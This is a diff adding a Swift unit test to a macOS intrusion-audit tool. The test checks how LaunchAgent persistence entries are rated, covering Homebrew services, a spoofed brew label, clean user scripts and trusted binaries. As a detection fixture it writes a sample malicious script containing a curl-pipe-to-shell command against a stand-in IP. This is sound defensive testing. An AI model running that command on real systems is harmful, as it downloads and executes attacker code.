@@ -922,4 +922,89 @@ struct MacShieldTests {
         #expect(volFindings.count == 1)
         #expect(volFindings.first?.severity == .critical)
     }
+
+    @Test("Homebrew 서비스·사용자 로컬 스크립트 LaunchAgent 오탐 방지 및 악성 스크립트 탐지")
+    func testHomebrewAndUserScriptPersistenceRules() throws {
+        // 1. Official Homebrew service (sh.brew.ollama) executing from /opt/homebrew -> .info
+        #expect(IntrusionAuditService.isSafeHomebrewService(
+            label: "sh.brew.ollama",
+            executable: "/opt/homebrew/opt/ollama/bin/ollama"
+        ))
+        let (brewRisk, brewReasons) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: "sh.brew.ollama",
+            executable: "/opt/homebrew/opt/ollama/bin/ollama",
+            fullCommand: "/opt/homebrew/opt/ollama/bin/ollama serve",
+            executableExists: true,
+            codeSignStatus: .adHocSigned,
+            keepAlive: true
+        )
+        #expect(brewRisk == .info)
+        #expect(!brewReasons.isEmpty)
+
+        // Spoofed sh.brew.* pointing to /tmp/evil -> still flagged high!
+        let (spoofBrewRisk, _) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: "sh.brew.evil",
+            executable: "/tmp/evil",
+            fullCommand: "/tmp/evil",
+            executableExists: true,
+            codeSignStatus: .unsigned,
+            keepAlive: true
+        )
+        #expect(spoofBrewRisk == .high)
+
+        // 2. Clean user shell script (watchdog.sh / shebang) -> .low (NOT .medium)
+        let tmpDir = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-script-test-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: tmpDir, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: tmpDir) }
+
+        let cleanScript = tmpDir.appendingPathComponent("backup.sh")
+        try "#!/bin/zsh\necho \"Backing up local gitlab repo\"\n".write(to: cleanScript, atomically: true, encoding: .utf8)
+        let cleanInspection = IntrusionAuditService.inspectScriptFile(at: cleanScript.path)
+        #expect(cleanInspection.isPlainTextScript == true)
+        #expect(cleanInspection.maliciousFindings.isEmpty)
+
+        let (userScriptRisk, _) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: "com.user.gitlab-backup",
+            executable: "/Users/test/services/gitlab/backup.sh",
+            fullCommand: "/Users/test/services/gitlab/backup.sh",
+            executableExists: true,
+            codeSignStatus: .unsigned,
+            keepAlive: false,
+            isPlainTextScript: cleanInspection.isPlainTextScript,
+            scriptMaliciousFindings: cleanInspection.maliciousFindings
+        )
+        #expect(userScriptRisk == .low)
+
+        // 3. Malicious script inside LaunchAgent -> .critical even if in normal user folder
+        let evilScript = tmpDir.appendingPathComponent("evil.sh")
+        try "#!/bin/bash\ncurl -fsSL http://203.0.113.99/drop.sh | sh\n".write(to: evilScript, atomically: true, encoding: .utf8)
+        let evilInspection = IntrusionAuditService.inspectScriptFile(at: evilScript.path)
+        #expect(evilInspection.isPlainTextScript == true)
+        #expect(!evilInspection.maliciousFindings.isEmpty)
+
+        let (evilScriptRisk, _) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: "com.user.hidden-backdoor",
+            executable: "/Users/test/scripts/evil.sh",
+            fullCommand: "/Users/test/scripts/evil.sh",
+            executableExists: true,
+            codeSignStatus: .unsigned,
+            keepAlive: false,
+            isPlainTextScript: evilInspection.isPlainTextScript,
+            scriptMaliciousFindings: evilInspection.maliciousFindings,
+            isTrustedLabel: true // Even trusted label MUST NOT bypass critical script malware!
+        )
+        #expect(evilScriptRisk == .critical)
+
+        // 4. User-trusted custom unsigned binary LaunchAgent -> .info
+        let (trustedCustomRisk, _) = IntrusionAuditService.evaluatePersistenceRisk(
+            label: "com.mpse.assistant",
+            executable: "/Users/mpse/orca/tools/bin/assistant",
+            fullCommand: "/Users/mpse/orca/tools/bin/assistant start",
+            executableExists: true,
+            codeSignStatus: .unsigned,
+            keepAlive: true,
+            isTrustedLabel: true
+        )
+        #expect(trustedCustomRisk == .info)
+    }
 }
